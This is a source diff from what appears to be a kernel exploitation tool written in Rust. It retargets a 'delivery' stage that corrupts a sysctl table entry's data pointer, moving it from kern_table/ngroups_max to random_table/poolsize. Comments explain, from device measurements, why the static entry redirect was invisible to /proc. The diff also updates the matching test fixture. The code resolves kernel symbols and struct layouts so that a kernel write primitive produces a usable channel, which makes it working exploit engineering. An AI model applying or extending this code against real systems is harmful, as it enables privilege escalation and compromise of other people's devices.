@@ -83,18 +83,31 @@ pub struct UhmFacts {
 /// is taken from it (the probe's fail-safe property).
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct UhmDelivery {
-    /// Image offset of `&kern_table[i].data` — the value write's target.
+    /// Image offset of `&random_table[0].data` — the value write's target.
     pub entry_data: u64,
-    /// Image offset of `ngroups_max` — the pointer the entry is left at (the
-    /// W1 scratch redirect happens at runtime; this is the validated symbol).
+    /// Image offset of `sysctl_poolsize` — the pointer the entry is left at
+    /// (the W1 scratch redirect happens at runtime; this is the validated
+    /// symbol).
     pub value: u64,
 }
 
-/// The probe entry's validated shape. `/proc/sys/kernel/ngroups_max` is
-/// `{ data = &ngroups_max, maxlen = 4, mode = 0444, handler = proc_dointvec }`;
+/// The probe entry's validated shape. `/proc/sys/kernel/random/poolsize` is
+/// `{ data = &sysctl_poolsize, maxlen = 4, mode = 0444, handler = proc_dointvec }`;
 /// a table that does not match every predicate yields no delivery block, which
 /// disables the stage (fail closed).
-const DELIVERY_NAME: &str = "ngroups_max";
+///
+/// The channel is deliberately not a `kern_table` file entry such as
+/// `ngroups_max`: `register_leaf_sysctl_tables()` copies the file entries of a
+/// table that mixes files and child directories into a boot-time `kcalloc`
+/// table (5.10/6.1 `fs/proc/proc_sysctl.c`), so a write to the static entry is
+/// invisible to `/proc`. Measured on the diting (2026-12-12): the live
+/// `ngroups_max` entry is a heap copy while the static entry redirect landed
+/// and nothing read it. `random_table` is a pure-file leaf table (a child of
+/// `kern_table` on 5.10; registered via `register_sysctl_init("kernel/random")`
+/// on 6.1/6.6), so it is registered in place.
+const DELIVERY_TABLE: &str = "random_table";
+const DELIVERY_NAME: &str = "poolsize";
+const DELIVERY_VALUE: &str = "sysctl_poolsize";
 const DELIVERY_MAXLEN: u32 = 4;
 const DELIVERY_MODE: u16 = 0o444;
 /// The 5.10 `struct ctl_table` (no BTF): size, data, maxlen, mode, handler.
@@ -251,7 +264,7 @@ fn read_cstr(kernel: &[u8], at: usize) -> Option<&str> {
     std::str::from_utf8(&rest[..end]).ok()
 }
 
-/// Derive the delivery probe's sysctl entry. The `kern_table` walk uses the
+/// Derive the delivery probe's sysctl entry. The `random_table` walk uses the
 /// image's BTF layout when present and the measured 5.10 layout otherwise (the
 /// diting's own table validates with it). Every predicate must match; the
 /// caller withholds the whole `umh` block otherwise.
@@ -262,8 +275,8 @@ fn delivery_facts(
     btf: Option<&Btf>,
 ) -> Option<UhmDelivery> {
     const CTL_TABLE_MAX: usize = 256;
-    let table_va = kallsyms::unique(symbols, "kern_table")?;
-    let value_va = kallsyms::unique(symbols, "ngroups_max")?;
+    let table_va = kallsyms::unique(symbols, DELIVERY_TABLE)?;
+    let value_va = kallsyms::unique(symbols, DELIVERY_VALUE)?;
     let value = value_va.checked_sub(base)?;
     let (stride, data_off, maxlen_off, mode_off, handler_off) = match btf {
         Some(btf) => (
@@ -527,7 +540,7 @@ mod tests {
         let base = KIMAGE_TEXT_BASE;
         let (table_off, value_off, name_off, handler_off) = (0x1000usize, 0x2000usize, 0x3000usize, 0x4000usize);
         let mut kernel = vec![0u8; 0x6000];
-        kernel[name_off..name_off + 12].copy_from_slice(b"ngroups_max\0");
+        kernel[name_off..name_off + 9].copy_from_slice(b"poolsize\0");
         let put = |kernel: &mut [u8], at: usize, bytes: &[u8]| {
             kernel[at..at + bytes.len()].copy_from_slice(bytes)
         };
@@ -539,8 +552,8 @@ mod tests {
         put(&mut kernel, entry + 0x20, &(base + handler_off as u64).to_le_bytes());
         let mut symbols: BTreeMap<String, BTreeSet<u64>> = BTreeMap::new();
         for (name, offset) in [
-            ("kern_table", table_off),
-            ("ngroups_max", value_off),
+            ("random_table", table_off),
+            ("sysctl_poolsize", value_off),
             ("proc_dointvec", handler_off),
         ] {
             symbols.insert(name.to_string(), BTreeSet::from([base + offset as u64]));
